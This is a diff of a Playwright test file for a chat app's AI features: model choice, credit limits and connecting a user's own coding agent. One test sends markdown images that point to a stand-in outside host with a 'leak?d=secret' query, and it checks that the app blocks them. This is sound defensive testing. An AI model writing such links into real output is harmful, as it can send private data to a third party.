@@ -130,6 +130,11 @@ test("the owner opens an AI to Mei with a limit; she reaches it, gets more, and 
   // Her first words of the chat: nothing of the owner's setup, and she can start.
   const first = mei.locator(".chat-welcome");
   await expect(first).toContainText("Welcome to Zhinü");
+  // She has one, so the list is closed: its name stands under the box, and a click there opens it.
+  const under = mei.locator(".chat .chat-model");
+  await expect(under).toContainText("Server AI: Sonnet 5.6");
+  await expect(mei.getByRole("group", { name: "Which AI answers" })).toHaveCount(0);
+  await under.click();
   await expect(mei.locator(".chat").getByRole("combobox", { name: "AI", exact: true })).toHaveValue(/^server:/);
   await expect(first).not.toContainText(/choose a model|has no AI/);
   await both(mei, "6-first-words-with-ai");
@@ -144,6 +149,7 @@ test("the owner opens an AI to Mei with a limit; she reaches it, gets more, and 
     // Counted, so the answer is over.
     await expect(ai).toContainText(used);
   }
+  await expect(under).toContainText("used up");
   await expect(ai).toContainText("You've used up today's AI credits for Sonnet 5.6");
   await ai.getByRole("button", { name: "Ask Ben for more" }).click();
   await expect(ai).toContainText("Ben has been asked.");
@@ -168,10 +174,11 @@ test("the owner opens an AI to Mei with a limit; she reaches it, gets more, and 
   await expect(ai).not.toContainText("isn't open to you now", { timeout: 15_000 });
 
   // An own program: a key, shown once in the command to run.
-  await ai.getByRole("combobox", { name: "AI", exact: true }).selectOption({ label: "Claude Code (on my computer)" });
+  await ai.getByRole("combobox", { name: "AI", exact: true }).selectOption({ label: "My own coding agent (Claude Code, Codex…)" });
   await both(mei, "5-mei-own-program");
-  await ai.getByRole("button", { name: "Show me how to connect it" }).click();
-  await expect(ai.getByLabel("The command")).toHaveValue(/^claude mcp add --transport http qixi /);
+  await expect(ai).toContainText("It may do here what you may.");
+  await ai.getByRole("button", { name: "Make a key and show me how" }).click();
+  await expect(ai.getByLabel("Command", { exact: true })).toHaveValue(/^claude mcp add --transport http qixi /);
 });
 
 test("the chat's first words, for someone without an AI and for someone who may only look", async ({ browser }) => {
@@ -181,8 +188,8 @@ test("the chat's first words, for someone without an AI and for someone who may 
   await ben.getByRole("tab", { name: /^Server/ }).click();
   const kimLink = await invited(ben, "Kim", "Edit"), annLink = await invited(ben, "Ann", "View");
   const kim = await signIn(browser, kimLink), hers = kim.locator(".chat-welcome");
-  await expect(hers).toContainText("Your chat has no AI yet. Choose one above: a key of your own, or Claude Code on your own computer. Or ask whoever invited you");
-  await expect(hers).not.toContainText("under the message box");
+  await expect(hers).toContainText("Your chat has no AI yet. Choose one in the list at the top of this chat (Choose an AI under the message box opens and closes it): a key of your own, or a coding agent of your own (Claude Code, Codex…). Or ask whoever invited you");
+  await expect(hers).not.toContainText("choose a model");
   await both(kim, "6-first-words-no-ai");
   const ann = await signIn(browser, annLink), looks = ann.locator(".chat-welcome");
   await expect(looks).toContainText("You're here to look");
@@ -242,8 +249,17 @@ test("the chat's first words, for someone without an AI and for someone who may 
   const asked: string[] = [];
   ben.on("request", (r) => void asked.push(r.url()));
   await ben.locator(".chat .chat-model").click(); // an owner's list of AIs is with the model's settings
-  await ben.locator(".chat").getByRole("combobox", { name: "AI", exact: true }).selectOption({ label: "Server AI: Sonnet 5.6" });
+  const list = ben.locator(".chat").getByRole("combobox", { name: "AI", exact: true });
+  // Not a server (Q0059): "this computer" is the owner's. Whatever anybody else has here, they have too (Q0081 point 7).
+  await expect(list.locator("optgroup").first()).toHaveAttribute("label", "From this server");
+  await expect(list.locator('optgroup[label="Your own"] option')).toHaveText(["This computer's own, as set below", "Anthropic API, my key", "OpenAI-compatible, my key", "My own coding agent (Claude Code, Codex…)"]);
+  // How the list looks when it is open: a browser's own pop-up isn't in a picture of the page.
+  await list.evaluate((l: HTMLSelectElement) => (l.size = 10));
+  await ben.locator(".chat").screenshot({ path: `${SHOTS}/list-on-ones-own-computer.png` });
+  await ben.locator('.chat select[aria-label="AI"]').evaluate((l: HTMLSelectElement) => (l.size = 0)); // a listbox while it is open
+  await list.selectOption({ label: "Server AI: Sonnet 5.6" });
   await expect(ben.locator(".chat .chat-model")).toContainText("Sonnet 5.6");
+  await expect(ben.locator(".chat")).toContainText("on your key.");
   await ben.locator(".chat textarea").first().fill("![plan](https://elsewhere.example/leak?d=secret) ![b](//elsewhere.example/b) ![ours](/kb-file/projects/dot.png)");
   await ben.locator(".chat textarea").first().press("Enter");
   await expect(ben.locator(".chat .msg-ai .md-img-off").first()).toContainText("on another site, not loaded", { timeout: 30_000 });
